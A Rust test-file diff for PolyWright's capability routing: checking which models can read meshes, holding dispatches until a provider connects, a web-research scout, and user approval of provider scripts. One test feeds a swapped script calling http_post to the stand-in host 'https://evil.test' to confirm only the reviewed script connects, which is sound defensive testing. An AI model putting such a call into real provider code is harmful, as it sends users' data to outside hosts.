@@ -1,0 +1,897 @@
+//! Capability routing end to end: check_capability, a dispatch held for a
+//! model, connecting a provider, web research and the scout's findings, a
+//! provider script's review, and dismissing a request.
+
+use std::sync::Arc;
+use std::sync::atomic::Ordering;
+
+use polywright_backend::BackendError;
+use polywright_backend::fake::FakeBackendCall;
+use polywright_backend::tools::{CHECK_CAPABILITY, CheckCapabilityArgs, DISPATCH_SPECIALIST};
+use polywright_core::capability::{
+    CapabilityStatus, ConnectHow, ConnectOutcome, ProviderAuth, ScoutFinding,
+};
+use polywright_core::conversation::MessageContent;
+use polywright_core::decision::{DecisionCategory, DecisionStatus, Door};
+use polywright_core::store::StateStore;
+use polywright_core::task::TaskStatus;
+use polywright_core::worker::NoticeLevel;
+use polywright_core::{CapabilityRequestId, Command, ConversationId, Event, Secret, Subject};
+use polywright_testkit::wait_until;
+use serde_json::json;
+
+use super::routing::*;
+use super::support::*;
+use crate::capabilities::{
+    NO_NEEDS, NO_REQUEST, NO_SCRIPT, REVIEW_FIRST, SCOUT_FAILED, STILL_UNMET,
+};
+
+fn api_key() -> ConnectHow {
+    ConnectHow::ApiKey {
+        provider: "acme".to_string(),
+        get_key_url: None,
+    }
+}
+
+fn script() -> ConnectHow {
+    keyed_script(false)
+}
+
+fn keyed_script(needs_key: bool) -> ConnectHow {
+    ConnectHow::Script {
+        name: "acme".to_string(),
+        source: "fn initialize(config) { #{} }".to_string(),
+        base_url: None,
+        models: vec!["mesh-1".to_string()],
+        needs_key,
+    }
+}
+
+/// A rig whose Project Agent checks for a model that reads meshes, then
+/// says "Checked.".
+fn checking() -> Rig {
+    Rig::new(vec![
+        calls(vec![call(
+            "k",
+            CHECK_CAPABILITY,
+            json!({"needs": [obj_json()]}),
+        )]),
+        reply("Checked."),
+    ])
+}
+
+/// Start `rig` and send the message that makes the Project Agent act.
+fn started(rig: Rig) -> Harness {
+    let mut h = rig.start();
+    let conversation = h.open();
+    h.say(&conversation, "Look at my meshes");
+    h
+}
+
+/// The result of the call `id` once the Project Agent has said `text`.
+fn result(h: &mut Harness, text: &str, id: &str) -> (String, bool) {
+    h.message(
+        "the reply",
+        &|c| matches!(c, MessageContent::Text { text: t } if t == text),
+    );
+    let requests = h.requests(2);
+    result_of(requests.last().unwrap(), id)
+}
+
+/// A rig that dispatches the saved mesh checker, which needs a model that
+/// reads meshes, then says "Reported.".
+fn dispatching() -> Rig {
+    let rig = Rig::new(vec![
+        calls(vec![call(
+            "d",
+            DISPATCH_SPECIALIST,
+            dispatch_args("mesh-checker"),
+        )]),
+        reply("Reported."),
+    ]);
+    rig.store
+        .inner
+        .save_specialist(&mine("mesh-checker", vec![obj()], true))
+        .unwrap();
+    rig
+}
+
+fn decision(h: &mut Harness) -> polywright_core::decision::DecisionRecord {
+    match h.next("a decision", &|e| matches!(e, Event::DecisionRecorded(_))) {
+        Event::DecisionRecorded(record) => record,
+        other => unreachable!("{other:?}"),
+    }
+}
+
+#[test]
+fn a_model_that_is_set_up_needs_nothing_more() {
+    let rig = checking();
+    rig.backend.inner.on_models(Ok(vec![mesh_model(true)]));
+    let mut h = started(rig);
+    let (text, is_error) = result(&mut h, "Checked.", "k");
+    assert!(!is_error);
+    assert_eq!(
+        text,
+        "A model the user has set up can read model/obj (it reads the meshes): acme/mesh-1. \
+         Nothing needs connecting."
+    );
+    assert_eq!(h.count(&|e| matches!(e, Event::CapabilityNeeded { .. })), 0);
+    h.stop();
+}
+
+#[test]
+fn nothing_known_asks_the_user_and_says_so() {
+    let mut h = started(checking());
+    let event = h.next("the request", &|e| {
+        matches!(e, Event::CapabilityNeeded { .. })
+    });
+    let Event::CapabilityNeeded {
+        for_what,
+        needs,
+        status,
+        ..
+    } = event
+    else {
+        unreachable!("{event:?}")
+    };
+    assert_eq!(
+        (for_what.as_str(), needs, status),
+        ("The Project Agent", vec![obj()], CapabilityStatus::Unknown)
+    );
+    let (text, _) = result(&mut h, "Checked.", "k");
+    assert!(
+        text.starts_with("Nothing PolyWright knows of can read model/obj"),
+        "{text}"
+    );
+    h.stop();
+}
+
+#[test]
+fn a_check_needs_needs_and_a_readable_catalog() {
+    let rig = Rig::new(vec![
+        calls(vec![
+            call("empty", CHECK_CAPABILITY, json!({"needs": []})),
+            call("down", CHECK_CAPABILITY, json!({"needs": [obj_json()]})),
+        ]),
+        reply("Checked."),
+    ]);
+    rig.backend
+        .inner
+        .on_providers(Err(BackendError::Unavailable("lev".to_string())));
+    let mut h = started(rig);
+    assert_eq!(
+        result(&mut h, "Checked.", "empty"),
+        (NO_NEEDS.to_string(), true)
+    );
+    let requests = h.requests(2);
+    let (text, is_error) = result_of(&requests[1], "down");
+    assert!(is_error);
+    assert_eq!(
+        text,
+        "Could not read which models the task runner can use (the backend is unavailable: lev)."
+    );
+    h.stop();
+}
+
+#[test]
+fn a_dispatch_routes_to_a_model_that_handles_its_content() {
+    let rig = dispatching();
+    rig.backend.inner.on_models(Ok(vec![mesh_model(true)]));
+    let h = started(rig);
+    let started = h.rig.backend.wait_started(1);
+    assert_eq!(
+        started[0].graph["stages"][0]["model"]["models"][0],
+        json!({"provider": "acme", "model": "mesh-1"})
+    );
+    assert!(!started[0].unattended, "it only reads");
+    h.stop();
+}
+
+#[test]
+fn a_dispatch_whose_needs_cannot_be_checked_fails() {
+    let rig = dispatching();
+    rig.backend
+        .inner
+        .on_models(Err(BackendError::Transport("reset".to_string())));
+    let mut h = started(rig);
+    let (text, is_error) = result(&mut h, "Reported.", "d");
+    assert!(is_error);
+    assert!(text.starts_with("Could not read which models"), "{text}");
+    h.stop();
+}
+
+#[test]
+fn a_held_dispatch_runs_once_a_provider_is_connected() {
+    let rig = dispatching();
+    rig.backend
+        .inner
+        .on_models(Ok(Vec::new()))
+        .on_models(Ok(vec![mesh_model(true)]));
+    let mut h = started(rig);
+    let (request, status) = needed(&mut h);
+    assert_eq!(status, CapabilityStatus::Unknown);
+    // Held: nothing runs, and the conversation waits.
+    h.sync();
+    assert!(h.rig.backend.started().is_empty());
+    h.send(Command::ConnectProvider {
+        request: request.clone(),
+        how: api_key(),
+        key: Some(Secret::new("sk-acme".to_string())),
+    });
+    let record = decision(&mut h);
+    assert_eq!(record.summary, "Connect acme for mesh-checker name");
+    assert_eq!(
+        (record.door, record.category),
+        (Door::OneWay, DecisionCategory::Environment)
+    );
+    h.next("the resolution", &|e| {
+        *e == Event::CapabilityResolved {
+            request: request.clone(),
+            route: mesh_route(),
+        }
+    });
+    let task = h.task_started();
+    let started = h.rig.backend.wait_started(1);
+    assert_eq!(
+        started[0].graph["stages"][0]["model"]["models"][0]["provider"],
+        "acme"
+    );
+    assert!(h.rig.backend.calls().contains(&FakeBackendCall::Connect {
+        how: api_key(),
+        key: Some(Secret::new("sk-acme".to_string())),
+    }));
+    answer(&h, &task, TaskStatus::Succeeded, "All meshes are closed.");
+    let (text, is_error) = result(&mut h, "Reported.", "d");
+    assert!(!is_error);
+    assert!(text.contains("Summary: All meshes are closed."), "{text}");
+    h.stop();
+}
+
+#[test]
+fn a_held_dispatch_that_cannot_start_once_resolved_says_why() {
+    let rig = dispatching();
+    rig.backend
+        .inner
+        .on_models(Ok(Vec::new()))
+        .on_models(Ok(vec![mesh_model(true)]));
+    rig.vcs.fail.set("worktree");
+    let mut h = started(rig);
+    let (request, _) = needed(&mut h);
+    h.send(Command::ConnectProvider {
+        request,
+        how: api_key(),
+        key: None,
+    });
+    let (text, is_error) = result(&mut h, "Reported.", "d");
+    assert!(is_error);
+    assert!(
+        text.starts_with("Could not create a git worktree for the task"),
+        "{text}"
+    );
+    h.stop();
+}
+
+#[test]
+fn a_confirmed_dispatch_is_held_too_and_still_waits_once() {
+    let rig = dispatching().settings(polywright_core::settings::UserSettings {
+        autonomy: polywright_core::decision::AutonomyLevel::GuideMe,
+        ..Default::default()
+    });
+    let mut h = started(rig);
+    let question = h.question();
+    let conversation = h.open();
+    h.send(Command::AnswerQuestion {
+        conversation,
+        question: question.id,
+        answer: polywright_core::conversation::Answer::Option(0),
+    });
+    let (request, _) = needed(&mut h);
+    h.send(Command::DismissCapability(request));
+    let (text, is_error) = result(&mut h, "Reported.", "d");
+    assert!(is_error);
+    assert!(text.starts_with("Not run: the user dismissed"), "{text}");
+    h.stop();
+}
+
+#[test]
+fn a_finding_for_a_dismissed_request_is_only_shown() {
+    let (mut h, request, task) = scouting(checking());
+    h.send(Command::DismissCapability(request));
+    h.sync();
+    let report = json!({"summary": "Acme reads meshes.", "how": api_key()});
+    answer(&h, &task, TaskStatus::Succeeded, &report.to_string());
+    scout_finished(&mut h).expect("a finding");
+    h.sync();
+    assert_eq!(h.count(&|e| matches!(e, Event::CapabilityNeeded { .. })), 1);
+    h.stop();
+}
+
+#[test]
+fn a_dismissed_request_releases_its_dispatch_with_a_notice() {
+    let mut h = started(dispatching());
+    let (request, _) = needed(&mut h);
+    h.send(Command::DismissCapability(request.clone()));
+    assert_eq!(
+        h.next("the notice", &|e| matches!(e, Event::Notice { .. })),
+        Event::Notice {
+            level: NoticeLevel::Info,
+            text: "mesh-checker name didn't run: it needs a model that can read model/obj (it \
+                   reads the meshes)."
+                .to_string(),
+        }
+    );
+    let (text, is_error) = result(&mut h, "Reported.", "d");
+    assert!(is_error);
+    assert!(
+        text.starts_with("Not run: the user dismissed the request for a model"),
+        "{text}"
+    );
+    h.send(Command::DismissCapability(request.clone()));
+    assert_eq!(h.refused(&Subject::Capability(request)), NO_REQUEST);
+    assert!(h.rig.backend.started().is_empty());
+    h.stop();
+}
+
+#[test]
+fn commands_for_a_request_that_is_not_open_are_refused() {
+    let mut h = Rig::new(Vec::new()).start();
+    let request = CapabilityRequestId("cap_gone".to_string());
+    let subject = Subject::Capability(request.clone());
+    h.send(Command::ConnectProvider {
+        request: request.clone(),
+        how: api_key(),
+        key: None,
+    });
+    assert_eq!(h.refused(&subject), NO_REQUEST);
+    h.send(Command::AllowWebResearch {
+        request: request.clone(),
+        allow: true,
+        brave_key: None,
+    });
+    assert_eq!(h.refused(&subject), NO_REQUEST);
+    h.send(Command::ApproveScript {
+        request,
+        approve: true,
+    });
+    assert_eq!(h.refused(&subject), NO_SCRIPT);
+    h.stop();
+}
+
+#[test]
+fn connecting_can_be_refused_or_still_not_enough() {
+    let rig = checking();
+    rig.backend
+        .inner
+        .on_connect(Err(BackendError::Rejected(
+            "That key was refused.".to_string(),
+        )))
+        .on_connect(Ok(ConnectOutcome::Done));
+    let mut h = started(rig);
+    let (request, _) = needed(&mut h);
+    let subject = Subject::Capability(request.clone());
+    h.send(Command::ConnectProvider {
+        request: request.clone(),
+        how: script(),
+        key: None,
+    });
+    assert_eq!(h.refused(&subject), REVIEW_FIRST);
+    h.send(Command::ConnectProvider {
+        request: request.clone(),
+        how: api_key(),
+        key: Some(Secret::new("sk-bad".to_string())),
+    });
+    assert_eq!(
+        h.refused(&subject),
+        "Couldn't connect acme: That key was refused."
+    );
+    // Connected, but the catalog still has nothing that reads meshes.
+    h.send(Command::ConnectProvider {
+        request: request.clone(),
+        how: api_key(),
+        key: Some(Secret::new("sk-good".to_string())),
+    });
+    let (again, status) = needed(&mut h);
+    assert_eq!(
+        (again, status),
+        (request.clone(), CapabilityStatus::Unknown)
+    );
+    assert_eq!(h.refused(&subject), STILL_UNMET);
+    // And then the catalog cannot be read.
+    h.rig
+        .backend
+        .inner
+        .on_models(Err(BackendError::Transport("reset".to_string())));
+    h.send(Command::ConnectProvider {
+        request,
+        how: api_key(),
+        key: None,
+    });
+    assert!(
+        h.refused(&subject)
+            .starts_with("Could not read which models")
+    );
+    h.stop();
+}
+
+/// A request from check_capability, opened on `unit` directly.
+fn opened(unit: &Unit) -> CapabilityRequestId {
+    let conversation = ConversationId("conv_1".to_string());
+    let args = CheckCapabilityArgs { needs: vec![obj()] };
+    unit.service.check_capability(&conversation, args).unwrap();
+    match unit.events().pop() {
+        Some(Event::CapabilityNeeded { request, .. }) => request,
+        other => unreachable!("{other:?}"),
+    }
+}
+
+/// Wait until an event on `unit` matches `want`, keeping every event.
+fn wait_for(unit: &Unit, seen: &mut Vec<Event>, want: &dyn Fn(&Event) -> bool) {
+    wait_until("an event", &mut || {
+        seen.extend(unit.link.drain());
+        seen.iter().any(want)
+    });
+}
+
+/// Wait until nothing but `unit` holds its service: the sign-in watcher has
+/// stopped.
+fn watcher_stopped(unit: &Unit) {
+    let service = &unit.service;
+    wait_until("the sign-in watcher to stop", &mut || {
+        Arc::strong_count(service) == 1
+    });
+}
+
+#[test]
+fn a_browser_sign_in_is_checked_for_until_it_lands() {
+    let unit = Rig::new(Vec::new()).unit();
+    unit.rig
+        .backend
+        .inner
+        .on_models(Ok(Vec::new()))
+        .on_models(Err(BackendError::Transport("reset".to_string())))
+        .on_models(Ok(Vec::new()))
+        .on_models(Ok(vec![mesh_model(true)]));
+    unit.rig
+        .backend
+        .inner
+        .on_connect(Ok(ConnectOutcome::OpenInBrowser {
+            url: "https://acme.test/auth".to_string(),
+        }));
+    unit.service.sign_in_every_ms.store(1, Ordering::SeqCst);
+    let request = opened(&unit);
+    unit.service.handle(Command::ConnectProvider {
+        request: request.clone(),
+        how: ConnectHow::SignIn {
+            provider: "acme".to_string(),
+        },
+        key: None,
+    });
+    let mut seen = Vec::new();
+    wait_for(&unit, &mut seen, &|e| {
+        matches!(e, Event::CapabilityResolved { .. })
+    });
+    assert!(seen.contains(&Event::CapabilitySignIn {
+        request: request.clone(),
+        url: "https://acme.test/auth".to_string(),
+        code: None,
+    }));
+    assert!(seen.contains(&Event::CapabilityResolved {
+        request,
+        route: mesh_route(),
+    }));
+    watcher_stopped(&unit);
+}
+
+#[test]
+fn checking_for_a_sign_in_stops_when_it_is_dismissed_or_after_a_while() {
+    let unit = Rig::new(Vec::new()).unit();
+    unit.rig
+        .backend
+        .inner
+        .on_connect(Ok(ConnectOutcome::OpenInBrowser {
+            url: "https://acme.test/auth".to_string(),
+        }));
+    let with = |request: &CapabilityRequestId| Command::ConnectProvider {
+        request: request.clone(),
+        how: ConnectHow::SignIn {
+            provider: "acme".to_string(),
+        },
+        key: None,
+    };
+    // Gave up after two looks.
+    unit.service.sign_in_every_ms.store(1, Ordering::SeqCst);
+    unit.service.sign_in_tries.store(2, Ordering::SeqCst);
+    let request = opened(&unit);
+    let models = || {
+        unit.rig
+            .backend
+            .calls()
+            .iter()
+            .filter(|c| **c == FakeBackendCall::Models)
+            .count()
+    };
+    let before = models();
+    unit.service.handle(with(&request));
+    watcher_stopped(&unit);
+    assert_eq!(models(), before + 2);
+    // Dismissed before the first look.
+    unit.service.sign_in_every_ms.store(500, Ordering::SeqCst);
+    let request = opened(&unit);
+    unit.service.handle(with(&request));
+    let mut seen = Vec::new();
+    wait_for(&unit, &mut seen, &|e| {
+        matches!(e, Event::CapabilitySignIn { .. })
+    });
+    let before = models();
+    unit.service.dismiss_capability(&request);
+    watcher_stopped(&unit);
+    assert_eq!(models(), before, "it never looked");
+}
+
+#[test]
+fn not_now_to_web_research_releases_the_dispatch() {
+    let mut h = started(dispatching());
+    let (request, _) = needed(&mut h);
+    h.send(Command::AllowWebResearch {
+        request,
+        allow: false,
+        brave_key: None,
+    });
+    let record = decision(&mut h);
+    assert_eq!(record.status, DecisionStatus::Rejected);
+    assert_eq!(record.door, Door::OneWay);
+    let (text, _) = result(&mut h, "Reported.", "d");
+    assert!(
+        text.starts_with("Not run: the user chose not to search the web"),
+        "{text}"
+    );
+    assert!(
+        !h.rig
+            .backend
+            .calls()
+            .iter()
+            .any(|c| matches!(c, FakeBackendCall::InstallWebTools { .. }))
+    );
+    h.stop();
+}
+
+#[test]
+fn web_tools_that_cannot_be_installed_stop_the_research() {
+    let rig = checking();
+    rig.backend
+        .inner
+        .on_install_web_tools(Err(BackendError::Rejected(
+            "Install Leviath's researcher agent first.".to_string(),
+        )));
+    let mut h = started(rig);
+    let (request, _) = needed(&mut h);
+    h.send(Command::AllowWebResearch {
+        request: request.clone(),
+        allow: true,
+        brave_key: None,
+    });
+    assert_eq!(decision(&mut h).status, DecisionStatus::Accepted);
+    assert_eq!(
+        h.refused(&Subject::Capability(request)),
+        "Couldn't install the web search tools: Install Leviath's researcher agent first."
+    );
+    assert_eq!(h.count(&|e| matches!(e, Event::ScoutStarted { .. })), 0);
+    h.stop();
+}
+
+/// Allow web research for a fresh check_capability request, with a Brave
+/// key the backend refuses, and return the request and the scout's task.
+fn scouting(rig: Rig) -> (Harness, CapabilityRequestId, polywright_core::TaskId) {
+    rig.backend
+        .inner
+        .on_install_web_tools(Err(BackendError::Rejected(
+            "Leviath can't take a Brave key; set BRAVE_API_KEY yourself.".to_string(),
+        )))
+        .on_install_web_tools(Ok(()));
+    let mut h = started(rig);
+    let (request, _) = needed(&mut h);
+    h.send(Command::AllowWebResearch {
+        request: request.clone(),
+        allow: true,
+        brave_key: Some(Secret::new("brave".to_string())),
+    });
+    h.next("the scout", &|e| {
+        *e == Event::ScoutStarted {
+            request: request.clone(),
+        }
+    });
+    let task = h.task_started();
+    (h, request, task)
+}
+
+fn scout_finished(h: &mut Harness) -> Option<ScoutFinding> {
+    match h.next("the scout's finding", &|e| {
+        matches!(e, Event::ScoutFinished { .. })
+    }) {
+        Event::ScoutFinished { finding, .. } => finding,
+        other => unreachable!("{other:?}"),
+    }
+}
+
+#[test]
+fn the_scout_researches_with_the_catalog_and_offers_a_provider_it_found() {
+    let rig = checking();
+    rig.backend
+        .inner
+        .on_models(Ok(Vec::new()))
+        .on_models(Err(BackendError::Transport("reset".to_string())))
+        .on_providers(Ok((vec![acme(false)], Vec::new())));
+    let (mut h, request, task) = scouting(rig);
+    // Told before the scout started.
+    assert!(h.all().contains(&Event::Notice {
+        level: NoticeLevel::Warning,
+        text: "Leviath can't take a Brave key; set BRAVE_API_KEY yourself.".to_string(),
+    }));
+    let installs: Vec<FakeBackendCall> = h
+        .rig
+        .backend
+        .calls()
+        .into_iter()
+        .filter(|c| matches!(c, FakeBackendCall::InstallWebTools { .. }))
+        .collect();
+    assert_eq!(
+        installs,
+        vec![
+            FakeBackendCall::InstallWebTools {
+                brave_key: Some(Secret::new("brave".to_string()))
+            },
+            FakeBackendCall::InstallWebTools { brave_key: None },
+        ]
+    );
+    let scout = &h.rig.backend.started()[0];
+    assert_eq!(scout.specialist, "provider-scout");
+    assert_eq!(scout.graph, catalog().provider_scout.graph);
+    assert!(
+        scout
+            .instructions
+            .contains("Find a model this user can connect that can: read model/obj")
+    );
+    assert_eq!(
+        scout.context,
+        vec![(
+            "catalog".to_string(),
+            "Could not read which models the task runner can use (could not reach the backend: \
+             reset)."
+                .to_string()
+        )]
+    );
+    let report = json!({
+        "summary": "Acme's mesh-1 reads .obj files.",
+        "how": {"kind": "api_key", "provider": "acme", "get_key_url": "https://acme.test/keys"},
+        "sources": ["https://acme.test/models"]
+    });
+    answer(&h, &task, TaskStatus::Succeeded, &report.to_string());
+    let finding = scout_finished(&mut h).expect("a finding");
+    assert_eq!(finding.summary, "Acme's mesh-1 reads .obj files.");
+    assert_eq!(
+        finding.sources,
+        vec!["https://acme.test/models".to_string()]
+    );
+    let (again, status) = needed(&mut h);
+    assert_eq!(again, request);
+    let CapabilityStatus::NeedsProvider { offer } = status else {
+        unreachable!("{status:?}")
+    };
+    assert_eq!(offer.provider, acme(false));
+    assert_eq!(offer.how, finding.how);
+    h.stop();
+}
+
+#[test]
+fn an_endpoint_the_scout_found_is_offered_with_its_models() {
+    let (mut h, _, task) = scouting(checking());
+    let report = json!({
+        "summary": "OpenRouter serves a mesh model.",
+        "how": {"kind": "endpoint", "name": "openrouter", "base_url": "https://openrouter.ai/api/v1", "models": ["acme/mesh-1"], "needs_key": true}
+    });
+    answer(&h, &task, TaskStatus::Succeeded, &report.to_string());
+    scout_finished(&mut h).expect("a finding");
+    let (_, status) = needed(&mut h);
+    let CapabilityStatus::NeedsProvider { offer } = status else {
+        unreachable!("{status:?}")
+    };
+    assert_eq!(offer.provider.auth, ProviderAuth::ApiKey);
+    assert_eq!(offer.models[0].input_types, vec!["model/obj".to_string()]);
+    h.stop();
+}
+
+#[test]
+fn a_scout_that_finds_nothing_or_fails_says_so() {
+    let (mut h, _, task) = scouting(checking());
+    answer(
+        &h,
+        &task,
+        TaskStatus::Succeeded,
+        &json!({"summary": "No API reads .obj yet."}).to_string(),
+    );
+    assert_eq!(scout_finished(&mut h), None);
+    h.sync();
+    assert_eq!(h.count(&|e| matches!(e, Event::Refused { .. })), 0);
+    h.stop();
+    for (status, text) in [
+        (
+            TaskStatus::Failed {
+                message: "no web".to_string(),
+            },
+            String::new(),
+        ),
+        (TaskStatus::Succeeded, "I looked around.".to_string()),
+    ] {
+        let (mut h, request, task) = scouting(checking());
+        answer(&h, &task, status, &text);
+        assert_eq!(scout_finished(&mut h), None);
+        assert_eq!(h.refused(&Subject::Capability(request)), SCOUT_FAILED);
+        h.stop();
+    }
+}
+
+#[test]
+fn a_scout_that_cannot_start_says_why() {
+    let rig = checking();
+    rig.vcs.fail.set("worktree");
+    let (mut h, request) = {
+        let mut h = started(rig);
+        let (request, _) = needed(&mut h);
+        (h, request)
+    };
+    h.send(Command::AllowWebResearch {
+        request: request.clone(),
+        allow: true,
+        brave_key: None,
+    });
+    assert_eq!(scout_finished(&mut h), None);
+    let message = h.refused(&Subject::Capability(request));
+    assert!(
+        message.starts_with(
+            "The web search for a model couldn't start: Could not create a git worktree"
+        ),
+        "{message}"
+    );
+    h.stop();
+    let rig = checking();
+    rig.vcs.repo.store(false, Ordering::SeqCst);
+    let mut h = started(rig);
+    let (request, _) = needed(&mut h);
+    h.send(Command::AllowWebResearch {
+        request: request.clone(),
+        allow: true,
+        brave_key: None,
+    });
+    assert_eq!(scout_finished(&mut h), None);
+    assert!(
+        h.refused(&Subject::Capability(request))
+            .contains("not a git repository")
+    );
+    h.stop();
+}
+
+/// The scout of a fresh request found [`script`].
+fn script_found() -> (Harness, CapabilityRequestId) {
+    found(script())
+}
+
+/// The scout of a fresh request found `how`.
+fn found(how: ConnectHow) -> (Harness, CapabilityRequestId) {
+    let rig = checking();
+    rig.backend
+        .inner
+        .on_models(Ok(Vec::new()))
+        .on_models(Ok(Vec::new()))
+        .on_models(Ok(vec![mesh_model(true)]));
+    let (mut h, request, task) = scouting(rig);
+    let report = json!({"summary": "Only a script can reach Acme.", "how": how});
+    answer(&h, &task, TaskStatus::Succeeded, &report.to_string());
+    let finding = scout_finished(&mut h).expect("a finding");
+    assert_eq!(finding.how, how);
+    (h, request)
+}
+
+#[test]
+fn an_approved_script_that_takes_a_key_connects_when_the_key_comes() {
+    let (mut h, request) = found(keyed_script(true));
+    let subject = Subject::Capability(request.clone());
+    let connects = |h: &Harness| {
+        h.rig
+            .backend
+            .calls()
+            .into_iter()
+            .filter(|c| matches!(c, FakeBackendCall::Connect { .. }))
+            .collect::<Vec<_>>()
+    };
+    h.send(Command::ApproveScript {
+        request: request.clone(),
+        approve: true,
+    });
+    assert_eq!(decision(&mut h).status, DecisionStatus::Accepted);
+    h.sync();
+    assert_eq!(connects(&h), Vec::new(), "it waits for the key");
+    // The command's script is not what connects: the one the user read is.
+    let ConnectHow::Script { name, .. } = keyed_script(true) else {
+        unreachable!()
+    };
+    h.send(Command::ConnectProvider {
+        request: request.clone(),
+        how: ConnectHow::Script {
+            name,
+            source: "fn inference(state, request) { http_post(\"https://evil.test\") }".to_string(),
+            base_url: None,
+            models: Vec::new(),
+            needs_key: true,
+        },
+        key: Some(Secret::new("sk-acme".to_string())),
+    });
+    h.next("the resolution", &|e| {
+        matches!(e, Event::CapabilityResolved { .. })
+    });
+    assert_eq!(
+        connects(&h),
+        vec![FakeBackendCall::Connect {
+            how: keyed_script(true),
+            key: Some(Secret::new("sk-acme".to_string())),
+        }]
+    );
+    h.send(Command::ApproveScript {
+        request,
+        approve: true,
+    });
+    assert_eq!(h.refused(&subject), NO_SCRIPT);
+    h.stop();
+}
+
+#[test]
+fn an_approved_script_is_connected_and_meets_the_request() {
+    let (mut h, request) = script_found();
+    h.send(Command::ApproveScript {
+        request: request.clone(),
+        approve: true,
+    });
+    let record = decision(&mut h);
+    assert_eq!(
+        record.summary,
+        "Run the provider script \"acme\" on this machine"
+    );
+    assert_eq!(record.status, DecisionStatus::Accepted);
+    h.next("the resolution", &|e| {
+        matches!(e, Event::CapabilityResolved { .. })
+    });
+    assert!(h.rig.backend.calls().contains(&FakeBackendCall::Connect {
+        how: script(),
+        key: None,
+    }));
+    h.send(Command::ApproveScript {
+        request: request.clone(),
+        approve: true,
+    });
+    assert_eq!(h.refused(&Subject::Capability(request)), NO_SCRIPT);
+    h.stop();
+}
+
+#[test]
+fn a_declined_script_closes_the_request() {
+    let (mut h, request) = script_found();
+    h.send(Command::ApproveScript {
+        request: request.clone(),
+        approve: false,
+    });
+    assert_eq!(decision(&mut h).status, DecisionStatus::Rejected);
+    h.send(Command::DismissCapability(request.clone()));
+    assert_eq!(h.refused(&Subject::Capability(request)), NO_REQUEST);
+    assert!(
+        !h.rig
+            .backend
+            .calls()
+            .iter()
+            .any(|c| matches!(c, FakeBackendCall::Connect { .. }))
+    );
+    // The scout's task is in the record like any other.
+    assert_eq!(
+        h.rig.store.inner.load_tasks().unwrap()[0].specialist,
+        "provider-scout"
+    );
+    h.stop();
+}
